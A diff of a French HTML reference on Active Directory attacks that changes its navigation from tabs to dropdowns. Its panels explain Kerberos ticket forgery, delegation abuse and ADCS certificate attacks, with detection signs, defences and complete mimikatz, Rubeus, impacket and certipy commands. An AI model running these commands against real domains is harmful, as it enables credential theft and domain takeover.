-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-gpo-abuse" aria-controls="ad-p-gpo-abuse" aria-selected="false" tabindex="-1" data-chemin="acl/gpo/gpo-abuse" data-panneau="gpo-abuse">GPO détournée</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Confiances" data-parent="confiances">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-extrasid" aria-controls="ad-p-extrasid" aria-selected="false" tabindex="-1" data-chemin="confiances/extrasid" data-panneau="extrasid">ExtraSID (enfant vers parent)</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-trust-ticket" aria-controls="ad-p-trust-ticket" aria-selected="false" tabindex="-1" data-chemin="confiances/trust-ticket" data-panneau="trust-ticket">Trust Ticket</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Exchange" data-parent="exchange">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-proxylogon" aria-controls="ad-p-proxylogon" aria-selected="false" tabindex="-1" data-chemin="exchange/proxylogon" data-panneau="proxylogon">ProxyLogon</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-proxyshell" aria-controls="ad-p-proxyshell" aria-selected="false" tabindex="-1" data-chemin="exchange/proxyshell" data-panneau="proxyshell">ProxyShell</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Écosystème" data-parent="ecosysteme">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm">SCCM / MECM</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sauvegardes">Sauvegardes</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/bdd">Bases de données</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/maj">Mises à jour</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : SCCM / MECM" data-parent="ecosysteme/sccm">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-pxe" aria-controls="ad-p-sccm-pxe" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-pxe" data-panneau="sccm-pxe">PXE : secrets dans les images</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-client-push" aria-controls="ad-p-sccm-client-push" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-client-push" data-panneau="sccm-client-push">Client push install</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sccm-naa" aria-controls="ad-p-sccm-naa" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sccm/sccm-naa" data-panneau="sccm-naa">NAA et secrets de stratégie</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Sauvegardes" data-parent="ecosysteme/sauvegardes">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sauvegardes-ntds" aria-controls="ad-p-sauvegardes-ntds" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/sauvegardes/sauvegardes-ntds" data-panneau="sauvegardes-ntds">Restaurer la base AD</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Bases de données" data-parent="ecosysteme/bdd">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-mssql-liens" aria-controls="ad-p-mssql-liens" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/bdd/mssql-liens" data-panneau="mssql-liens">MSSQL : liens de confiance</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Mises à jour" data-parent="ecosysteme/maj">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-wsus" aria-controls="ad-p-wsus" aria-selected="false" tabindex="-1" data-chemin="ecosysteme/maj/wsus" data-panneau="wsus">WSUS</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Mouvement latéral" data-parent="lateral">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-pass-the-hash" aria-controls="ad-p-pass-the-hash" aria-selected="false" tabindex="-1" data-chemin="lateral/pass-the-hash" data-panneau="pass-the-hash">Pass-the-Hash</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-pass-the-ticket" aria-controls="ad-p-pass-the-ticket" aria-selected="false" tabindex="-1" data-chemin="lateral/pass-the-ticket" data-panneau="pass-the-ticket">Pass-the-Ticket</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-pass-the-certificate" aria-controls="ad-p-pass-the-certificate" aria-selected="false" tabindex="-1" data-chemin="lateral/pass-the-certificate" data-panneau="pass-the-certificate">Pass-the-Certificate</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-execution-distante" aria-controls="ad-p-execution-distante" aria-selected="false" tabindex="-1" data-chemin="lateral/execution-distante" data-panneau="execution-distante">Exécution distante</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Escalade locale Windows" data-parent="local">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-potato" aria-controls="ad-p-potato" aria-selected="false" tabindex="-1" data-chemin="local/potato" data-panneau="potato">Potato</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-privileges" aria-controls="ad-p-privileges" aria-selected="false" tabindex="-1" data-chemin="local/privileges" data-panneau="privileges">Privilèges abusables</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-groupes-integres" aria-controls="ad-p-groupes-integres" aria-selected="false" tabindex="-1" data-chemin="local/groupes-integres" data-panneau="groupes-integres">Groupes intégrés</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-printnightmare" aria-controls="ad-p-printnightmare" aria-selected="false" tabindex="-1" data-chemin="local/printnightmare" data-panneau="printnightmare">PrintNightmare</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-uac-bypass" aria-controls="ad-p-uac-bypass" aria-selected="false" tabindex="-1" data-chemin="local/uac-bypass" data-panneau="uac-bypass">Contournement d&#39;UAC</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Persistance domaine" data-parent="persistence">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-skeleton-key" aria-controls="ad-p-skeleton-key" aria-selected="false" tabindex="-1" data-chemin="persistence/skeleton-key" data-panneau="skeleton-key">Skeleton Key</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-dcshadow" aria-controls="ad-p-dcshadow" aria-selected="false" tabindex="-1" data-chemin="persistence/dcshadow" data-panneau="dcshadow">DCShadow</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-adminsdholder" aria-controls="ad-p-adminsdholder" aria-selected="false" tabindex="-1" data-chemin="persistence/adminsdholder" data-panneau="adminsdholder">AdminSDHolder</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-sid-history" aria-controls="ad-p-sid-history" aria-selected="false" tabindex="-1" data-chemin="persistence/sid-history" data-panneau="sid-history">SID History</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-krbtgt-double-reset" aria-controls="ad-p-krbtgt-double-reset" aria-selected="false" tabindex="-1" data-chemin="persistence/krbtgt-double-reset" data-panneau="krbtgt-double-reset">krbtgt : réinitialiser deux fois</button>
-  </div>
-  <div class="ad-barre ad-barre--sous" role="tablist" aria-label="Sous-familles de Hybride Entra ID &amp; ADFS" data-parent="hybride">
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="hybride/connect">Entra Connect</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="hybride/cloud">AD vers le cloud</button>
-    <button type="button" class="ad-onglet ad-onglet--sous" role="tab" aria-selected="false" tabindex="-1" data-chemin="hybride/adfs">ADFS</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : Entra Connect" data-parent="hybride/connect">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-adsync" aria-controls="ad-p-adsync" aria-selected="false" tabindex="-1" data-chemin="hybride/connect/adsync" data-panneau="adsync">Compte de synchronisation</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-syncvalence" aria-controls="ad-p-syncvalence" aria-selected="false" tabindex="-1" data-chemin="hybride/connect/syncvalence" data-panneau="syncvalence">Syncvalence</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-seamless-sso" aria-controls="ad-p-seamless-sso" aria-selected="false" tabindex="-1" data-chemin="hybride/connect/seamless-sso" data-panneau="seamless-sso">Seamless SSO</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : AD vers le cloud" data-parent="hybride/cloud">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-cloud-kerberos-trust" aria-controls="ad-p-cloud-kerberos-trust" aria-selected="false" tabindex="-1" data-chemin="hybride/cloud/cloud-kerberos-trust" data-panneau="cloud-kerberos-trust">Cloud Kerberos trust</button>
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-prt-theft" aria-controls="ad-p-prt-theft" aria-selected="false" tabindex="-1" data-chemin="hybride/cloud/prt-theft" data-panneau="prt-theft">Vol de PRT</button>
-  </div>
-  <div class="ad-barre ad-barre--feuilles" role="tablist" aria-label="Attaques : ADFS" data-parent="hybride/adfs">
-    <button type="button" class="ad-onglet ad-onglet--feuille" role="tab" id="ad-t-adfs-golden" aria-controls="ad-p-adfs-golden" aria-selected="false" tabindex="-1" data-chemin="hybride/adfs/adfs-golden" data-panneau="adfs-golden">Golden Federation</button>
+  <div class="ad-controles">
+    <label class="ad-choix">Famille
+      <select data-select="famille" aria-label="Famille d'attaques">
+        <option value="kerberos">Kerberos</option>
+        <option value="delegations">Délégations</option>
+        <option value="adcs">Certificats (ADCS)</option>
+        <option value="relay">Relais NTLM &amp; coercition</option>
+        <option value="reseau">Empoisonnement réseau</option>
+        <option value="credentials">Credentials</option>
+        <option value="acl">ACL &amp; GPO</option>
+        <option value="confiances">Confiances</option>
+        <option value="exchange">Exchange</option>
+        <option value="ecosysteme">Écosystème</option>
+        <option value="lateral">Mouvement latéral</option>
+        <option value="local">Escalade locale Windows</option>
+        <option value="persistence">Persistance domaine</option>
+        <option value="hybride">Hybride Entra ID &amp; ADFS</option>
+      </select>
+    </label>
+    <label class="ad-choix ad-choix--sous" data-choix-sous hidden>Sous-famille
+      <select data-select="sous" aria-label="Sous-famille" disabled></select>
+    </label>
+    <label class="ad-choix ad-choix--attaque">Attaque
+      <select data-select="attaque" aria-label="Attaque" disabled></select>
+    </label>
+    <div class="ad-recherche">
+      <input type="search" data-recherche placeholder="Rechercher une attaque…" aria-label="Rechercher une attaque" autocomplete="off" spellcheck="false">
+      <ul class="ad-resultats" data-resultats hidden></ul>
+    </div>
   </div>
 
   <div class="ad-panneaux">
-    <article class="ad-panneau" role="tabpanel" id="ad-p-kerberos-cles" aria-labelledby="ad-t-kerberos-cles" data-panneau="kerberos-cles">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-kerberos-cles" aria-label="Kerberos : qui chiffre quoi" data-panneau="kerberos-cles">
       <h2>Kerberos : qui chiffre quoi</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Trois clés, trois tickets. Avant de lire les attaques, il faut voir qui chiffre quoi : le client scelle sa demande avec la clé de son compte, le KDC scelle le TGT avec la clé <code>krbtgt</code>, et le ticket de service avec la clé du service. Chaque clé volée ouvre une attaque différente.</div>
@@ -432,7 +263,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">Le <strong>PAC</strong> (liste de groupes, SID, droits) voyage à l&rsquo;intérieur du TGT et du ticket de service — c&rsquo;est lui que les forges de tickets falsifient.</div>
       <div class="ad-point">Un ticket n&rsquo;appelle pas le KDC à chaque usage : présenter un ticket de service forgé ne laisse <strong>aucune trace</strong> sur le contrôleur de domaine.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-kerberoasting" aria-labelledby="ad-t-kerberoasting" data-panneau="kerberoasting">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-kerberoasting" aria-label="Kerberoasting" data-panneau="kerberoasting">
       <h2>Kerberoasting</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un compte du domaine, sans privilège particulier, suffit pour demander un ticket de service (TGS). Le contrôleur de domaine le chiffre avec la clé du compte de service : l&rsquo;attaquant n&rsquo;a plus qu&rsquo;à le craquer hors ligne — vite si RC4, lentement si AES-256.</div>
@@ -451,7 +282,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><strong>RC4 forcé</strong> : <code>Options</code> à 0x40810010 et etype 0x17 pour un service qui a une clé AES — signature typique de Rubeus <code>kerberoast</code>.</div>
       <div class="ad-point"><strong>Parade</strong> : mots de passe de service longs (25+ caractères) et aléatoires, comptes gMSA, désactivation de RC4.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-as-rep-roasting" aria-labelledby="ad-t-as-rep-roasting" data-panneau="as-rep-roasting">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-as-rep-roasting" aria-label="AS-REP Roasting" data-panneau="as-rep-roasting">
       <h2>AS-REP Roasting</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le pendant du Kerberoasting, côté TGT. Pour un compte dont la pré-authentification est désactivée, le KDC répond à n&rsquo;importe qui avec un AS-REP scellé par la clé du compte. Pas de mot de passe demandé, pas de vérification : le hash part dans la nature.</div>
@@ -476,7 +307,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-GetNPUsers domaine/ -usersfile comptes.txt -format hashcat -outputfile hashes.txt</code></div>
       <div class="ad-point"><code>hashcat -m 18200 hashes.txt wordlist.txt</code> ; côté Windows, <code>Rubeus asreproast /format:hashcat</code>.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-golden-ticket" aria-labelledby="ad-t-golden-ticket" data-panneau="golden-ticket">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-golden-ticket" aria-label="Golden Ticket" data-panneau="golden-ticket">
       <h2>Golden Ticket</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Avec le hash du compte <code>krbtgt</code>, on ne vole plus de ticket : on les fabrique. Un Golden Ticket est un TGT forgé pour n&rsquo;importe quel utilisateur, avec n&rsquo;importe quels groupes, valable dix ans. Le KDC le déchiffre avec sa propre clé et le reconnaît comme légitime.</div>
@@ -498,7 +329,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -nthash &lt;hash_krbtgt&gt; -domain-sid S-1-5-21-… administrateur</code> puis <code>export KRB5CCNAME=administrateur.ccache</code>.</div>
       <div class="ad-point">Côté Windows : <code>mimikatz &quot;kerberos::golden /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /krbtgt:&lt;hash&gt; /id:500 /ptt&quot;</code>.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-silver-ticket" aria-labelledby="ad-t-silver-ticket" data-panneau="silver-ticket">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-silver-ticket" aria-label="Silver Ticket" data-panneau="silver-ticket">
       <h2>Silver Ticket</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Pas besoin du hash <code>krbtgt</code> : avec la clé d&rsquo;un seul compte de service, on forge directement le ticket de service. Le contrôleur de domaine n&rsquo;est jamais sollicité, et le service, lui, déchiffre avec sa propre clé : pour lui, tout est normal.</div>
@@ -524,7 +355,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-ticketer -domain domaine.lab -nthash &lt;hash_service&gt; -spn cifs/srv01.domaine.lab administrateur</code>.</div>
       <div class="ad-point">Côté Windows : <code>Rubeus silver /user:Administrateur /service:cifs /target:srv01.domaine.lab /rc4:&lt;hash&gt; /ptt</code>.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-diamond-ticket" aria-labelledby="ad-t-diamond-ticket" data-panneau="diamond-ticket">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-diamond-ticket" aria-label="Diamond Ticket" data-panneau="diamond-ticket">
       <h2>Diamond Ticket</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Pas un ticket fabriqué de toutes pièces : on demande au KDC un TGT parfaitement légitime pour notre compte, on le déchiffre avec la clé AES de <code>krbtgt</code>, on réécrit le PAC, et on le scelle de nouveau. Presque tout le ticket reste vrai — c&rsquo;est ce qui le rend discret.</div>
@@ -545,7 +376,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>Rubeus diamond /aes256:&lt;clé krbtgt&gt; /user:utilisateur /password:motdepasse /createnetonly:1</code></div>
       <div class="ad-point">Sapphire : <code>Rubeus sapphire</code> (même principe, PAC partiellement réécrit).</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-overpass-the-hash" aria-labelledby="ad-t-overpass-the-hash" data-panneau="overpass-the-hash">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-overpass-the-hash" aria-label="Overpass-the-Hash (Pass-the-Key)" data-panneau="overpass-the-hash">
       <h2>Overpass-the-Hash (Pass-the-Key)</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Avec le hash NTLM d&rsquo;un compte, on fabrique soi-même la pré-authentification Kerberos et on obtient un vrai TGT. Le hash NTLM est littéralement la clé Kerberos RC4 du compte : le KDC ne voit pas la différence.</div>
@@ -568,7 +399,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-getTGT domaine.lab/utilisateur -hashes :&lt;hash&gt;</code></div>
       <div class="ad-point">mimikatz <code>sekurlsa::pth /user:utilisateur /rc4:&lt;hash&gt; /domain:domaine.lab</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-rbcd" aria-labelledby="ad-t-rbcd" data-panneau="rbcd">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-rbcd" aria-label="RBCD" data-panneau="rbcd">
       <h2>RBCD</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Resource-Based Constrained Delegation. Aucun mot de passe en poche, mais un droit d&rsquo;écriture sur un serveur : on y inscrit l&rsquo;autorisation « ce compte peut agir au nom de n&rsquo;importe qui ». Le KDC s&rsquo;exécute et délivre un ticket d&rsquo;administrateur pour cette machine.</div>
@@ -591,7 +422,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-rbcd domaine/user -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -action write</code>.</div>
       <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/PC-MALVEILLANT$ -hashes :&lt;hash&gt;</code> — puis <code>export KRB5CCNAME</code> et <code>impacket-psexec -k -no-pass</code>.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-contrainte" aria-labelledby="ad-t-delegation-contrainte" data-panneau="delegation-contrainte">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-contrainte" aria-label="Délégation contrainte classique" data-panneau="delegation-contrainte">
       <h2>Délégation contrainte classique</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un compte de service est autorisé par l&rsquo;administrateur à agir au nom des utilisateurs vers une liste de services. En compromettant ce compte, on obtient un ticket d&rsquo;administrateur pour chacun de ces services — sans jamais connaître un mot de passe.</div>
@@ -617,7 +448,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/svc-web -hashes :&lt;hash&gt;</code></div>
       <div class="ad-point">Rubeus <code>s4u /user:svc-web /rc4:&lt;hash&gt; /impersonateuser:administrateur /msdsspn:cifs/srv01</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-s4u2self" aria-labelledby="ad-t-s4u2self" data-panneau="s4u2self">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-s4u2self" aria-label="S4U2Self" data-panneau="s4u2self">
       <h2>S4U2Self</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Tout compte qui porte un SPN peut demander au KDC un ticket « pour n&rsquo;importe quel utilisateur, vers lui-même ». Avec la clé du compte machine d&rsquo;un serveur, on obtient un ticket d&rsquo;administrateur pour ce serveur — sans toucher au domaine.</div>
@@ -641,7 +472,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>Rubeus s4u /self /impersonateuser:administrateur /altservice:cifs/srv01 /rc4:&lt;hash&gt;</code></div>
       <div class="ad-point"><code>impacket-getST -self -impersonate administrateur -spn cifs/srv01.domaine.lab domaine/srv01 -hashes :&lt;hash&gt;</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-non-contrainte" aria-labelledby="ad-t-delegation-non-contrainte" data-panneau="delegation-non-contrainte">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-delegation-non-contrainte" aria-label="Délégation non contrainte" data-panneau="delegation-non-contrainte">
       <h2>Délégation non contrainte</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un serveur en délégation non contrainte conserve en clair, dans LSASS, le TGT de quiconque s&rsquo;authentifie chez lui en Kerberos. On y récolte les TGT de tous — et avec PrinterBug, celui du contrôleur de domaine lui-même.</div>
@@ -662,7 +493,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>Rubeus monitor /interval:5 /filteruser:DC$</code> — capture les TGT entrants</div>
       <div class="ad-point"><code>SpoolSample</code> / <code>printerbug.py</code> pour la coercition</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc1" aria-labelledby="ad-t-esc1" data-panneau="esc1">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc1" aria-label="ESC1" data-panneau="esc1">
       <h2>ESC1</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un modèle de certificat mal configuré laisse l&rsquo;inscrit écrire lui-même son identité dans la demande. On demande donc un certificat au nom de l&rsquo;administrateur du domaine, la CA le signe, et ce bout de papier ouvre toutes les portes — y compris Kerberos.</div>
@@ -689,7 +520,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy find -dc-ip 10.0.0.10 -u user -p mdp -vulnerable</code>.</div>
       <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ModeleVulnerable -upn administrateur -dc-ip 10.0.0.10</code> puis <code>certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10</code>.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc2-esc3" aria-labelledby="ad-t-esc2-esc3" data-panneau="esc2-esc3">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc2-esc3" aria-label="ESC2 &amp; ESC3" data-panneau="esc2-esc3">
       <h2>ESC2 &amp; ESC3</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">ESC2 : un modèle à l&rsquo;EKU « Any Purpose » ou sans EKU sert à tout, dont l&rsquo;authentification client. ESC3 : un modèle à l&rsquo;EKU « Certificate Request Agent » permet de demander des certificats au nom d&rsquo;autres personnes. Deux routes vers le même certificat admin.</div>
@@ -711,7 +542,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ModeleAgent</code> puis demande pour l&rsquo;admin</div>
       <div class="ad-point"><code>certipy auth -pfx admin.pfx</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc4" aria-labelledby="ad-t-esc4" data-panneau="esc4">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc4" aria-label="ESC4" data-panneau="esc4">
       <h2>ESC4</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">On n&rsquo;a aucun droit d&rsquo;inscription spécial, mais un droit d&rsquo;écriture sur l&rsquo;objet « modèle ». On rend le modèle vulnérable (ESC1), on demande le certificat, puis on restaure le modèle : une modification temporaire, jamais visible après coup.</div>
@@ -732,7 +563,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy template -ca REDFISH-CA -template ModeleVulnerable -write-default-configuration</code> — puis retour à la config d&rsquo;origine</div>
       <div class="ad-point"><code>certipy req</code> et <code>certipy auth</code> comme en ESC1</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc6" aria-labelledby="ad-t-esc6" data-panneau="esc6">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc6" aria-label="ESC6" data-panneau="esc6">
       <h2>ESC6</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Si la CA a le drapeau EDITF_ATTRIBUTESUBJECTALTNAME2, elle accepte un SAN fourni par l&rsquo;inscrit dans n&rsquo;importe quelle demande, quel que soit le modèle. L&rsquo;effet d&rsquo;ESC1 — mais sur tous les modèles d&rsquo;un coup.</div>
@@ -751,7 +582,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point"><code>certipy req -ca REDFISH-CA -template Utilisateur -upn administrateur</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc15" aria-labelledby="ad-t-esc15" data-panneau="esc15">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc15" aria-label="ESC15" data-panneau="esc15">
       <h2>ESC15</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Les modèles « Schema Version 1 », hérités de Windows 2000, ne contrôlent pas les stratégies d&rsquo;application envoyées dans la demande : on injecte l&rsquo;EKU de son choix dans la CSR — Client Authentication, ou agent d&rsquo;inscription. CVE-2024-49019.</div>
@@ -771,7 +602,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point"><code>certipy req -ca REDFISH-CA -template WebServer -upn administrateur -application-policies 'Client Authentication'</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc8" aria-labelledby="ad-t-esc8" data-panneau="esc8">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc8" aria-label="ESC8" data-panneau="esc8">
       <h2>ESC8</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">L&rsquo;interface web d&rsquo;inscription de la CA accepte l&rsquo;authentification NTLM. On force une machine à s&rsquo;authentifier chez nous et on relaie sa négociation vers cette interface : elle délivre un certificat au nom de la victime.</div>
@@ -792,7 +623,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>ntlmrelayx.py -t http://ca.domaine.lab/certsrv/certfnsh.asp --adcs --smb-server-port 445</code></div>
       <div class="ad-point"><code>certipy relay -target http://ca.domaine.lab</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc11" aria-labelledby="ad-t-esc11" data-panneau="esc11">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc11" aria-label="ESC11" data-panneau="esc11">
       <h2>ESC11</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Même relais NTLM qu&rsquo;ESC8, mais vers l&rsquo;interface RPC d&rsquo;inscription de la CA (ICPR), lorsque la signature RPC n&rsquo;est pas exigée. Résultat identique : un certificat au nom de la machine relayée.</div>
@@ -812,7 +643,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>ntlmrelayx.py -t rpc://ca.domaine.lab -rpc-mode ICPR -icpr-ca-name REDFISH-CA</code></div>
       <div class="ad-point"><code>certipy relay -target rpc://ca.domaine.lab</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc9" aria-labelledby="ad-t-esc9" data-panneau="esc9">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc9" aria-label="ESC9" data-panneau="esc9">
       <h2>ESC9</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un modèle sans extension de sécurité (pas de SID dans le certificat) et un DC en correspondance faible : le KDC reconnaît alors le certificat par l&rsquo;UPN qu&rsquo;il porte. Or l&rsquo;UPN se modifie par LDAP sur un compte qu&rsquo;on contrôle déjà.</div>
